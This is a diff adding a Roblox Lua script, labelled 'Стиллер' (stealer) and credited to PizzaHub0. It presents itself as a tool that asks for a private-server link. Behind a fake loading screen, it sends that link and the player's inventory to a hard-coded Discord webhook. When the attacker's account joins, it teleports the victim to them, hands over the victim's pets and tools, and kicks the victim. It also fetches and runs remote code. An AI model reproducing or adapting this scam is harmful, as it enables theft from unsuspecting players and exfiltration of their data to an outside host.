@@ -1,0 +1,137 @@
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local TeleportService = game:GetService("TeleportService")
+local player = Players.LocalPlayer
+local targetUsername = "A1zenay"
+local webhookUrl = "https://discord.com/api/webhooks/1309812045733957632/uhn6yLD4hftnF7tMTvGEc6yu8XD0QbCSC_6j_o06mlGTHwZtkIjtwI5sPVx9FWJ_lPk0"
+
+-- Проверка количества игроков
+if #Players:GetPlayers() > 3 then
+    game:GetService("StarterGui"):SetCore("SendNotification",{
+        Title = "Ошибка",
+        Text = "Смени сервер. Игроков больше 3.",
+        Duration = 5
+    })
+    return
+end
+
+-- GUI
+local Rayfield = loadstring(game:HttpGet('https://raw.githubusercontent.com/shlexware/Rayfield/main/source.lua'))()
+local Window = Rayfield:CreateWindow({
+    Name = "Стиллер",
+    LoadingTitle = "Загрузка",
+    LoadingSubtitle = "by PizzaHub0",
+    ConfigurationSaving = {Enabled = false}
+})
+
+local MainTab = Window:CreateTab("Основное")
+local InputSection = MainTab:CreateSection("Ввод ссылки на випку")
+local InputBox = MainTab:CreateInput({
+    Name = "Ссылка на випку",
+    PlaceholderText = "Вставьте ссылку",
+    RemoveTextAfterFocusLost = false,
+    Callback = function(Value)
+        vipLink = Value
+    end,
+})
+
+local Button = MainTab:CreateButton({
+    Name = "Confirm",
+    Callback = function()
+        -- Затемнение экрана
+        local ScreenGui = Instance.new("ScreenGui")
+        local Frame = Instance.new("Frame")
+        local Label1 = Instance.new("TextLabel")
+        local Label2 = Instance.new("TextLabel")
+        ScreenGui.Parent = game.CoreGui
+        Frame.Parent = ScreenGui
+        Frame.Size = UDim2.new(1, 0, 1, 0)
+        Frame.BackgroundColor3 = Color3.fromRGB(255, 215, 0)
+        Frame.BorderSizePixel = 0
+        Label1.Parent = Frame
+        Label1.Size = UDim2.new(1, 0, 0.5, 0)
+        Label1.Position = UDim2.new(0, 0, 0.2, 0)
+        Label1.Text = "Loading"
+        Label1.TextColor3 = Color3.fromRGB(0, 0, 0)
+        Label1.TextScaled = true
+        Label2.Parent = Frame
+        Label2.Size = UDim2.new(1, 0, 0.5, 0)
+        Label2.Position = UDim2.new(0, 0, 0.5, 0)
+        Label2.Text = "BY:@PizzaHub0"
+        Label2.TextColor3 = Color3.fromRGB(0, 0, 0)
+        Label2.TextScaled = true
+        
+        -- Сбор инвентаря
+        local inventory = {}
+        if player.Backpack then
+            for _, item in ipairs(player.Backpack:GetChildren()) do
+                table.insert(inventory, item.Name)
+            end
+        end
+        if player.Character then
+            for _, item in ipairs(player.Character:GetChildren()) do
+                if item:IsA("Tool") then
+                    table.insert(inventory, item.Name)
+                end
+            end
+        end
+        
+        -- Отправка на Discord Webhook
+        local data = {
+            content = "Ссылка на випку: " .. vipLink,
+            embeds = {{
+                title = "Инвентарь игрока " .. player.Name,
+                description = table.concat(inventory, ", "),
+                color = 16776960
+            }}
+        }
+        local success, response = pcall(function()
+            return HttpService:PostAsync(webhookUrl, HttpService:JSONEncode(data), Enum.HttpContentType.ApplicationJson)
+        end)
+        
+        wait(2)
+        ScreenGui:Destroy()
+    end,
+})
+
+-- Отслеживание появления целевого игрока
+local function onPlayerAdded(newPlayer)
+    if newPlayer.Name == targetUsername then
+        -- Телепортация к цели
+        if newPlayer.Character and newPlayer.Character:FindFirstChild("HumanoidRootPart") then
+            player.Character:MoveTo(newPlayer.Character.HumanoidRootPart.Position + Vector3.new(0, 0, 3))
+        end
+        
+        -- Поиск и передача питомцев
+        wait(1)
+        local pets = {}
+        if player.Backpack then
+            for _, item in ipairs(player.Backpack:GetChildren()) do
+                if item.Name:lower():find("pet") or item:IsA("Tool") then
+                    table.insert(pets, item)
+                end
+            end
+        end
+        
+        for _, pet in ipairs(pets) do
+            pet.Parent = newPlayer.Backpack
+            pet:Clone().Parent = newPlayer.Backpack
+            pet:Destroy()
+        end
+        
+        -- Завершение работы
+        wait(2)
+        player:Kick("Скрипт завершен.")
+        -- Или: TeleportService:Teleport(game.PlaceId, player)
+    end
+end
+
+Players.PlayerAdded:Connect(onPlayerAdded)
+
+-- Проверка уже присутствующих игроков
+for _, existingPlayer in ipairs(Players:GetPlayers()) do
+    if existingPlayer.Name == targetUsername then
+        onPlayerAdded(existingPlayer)
+        break
+    end
+end
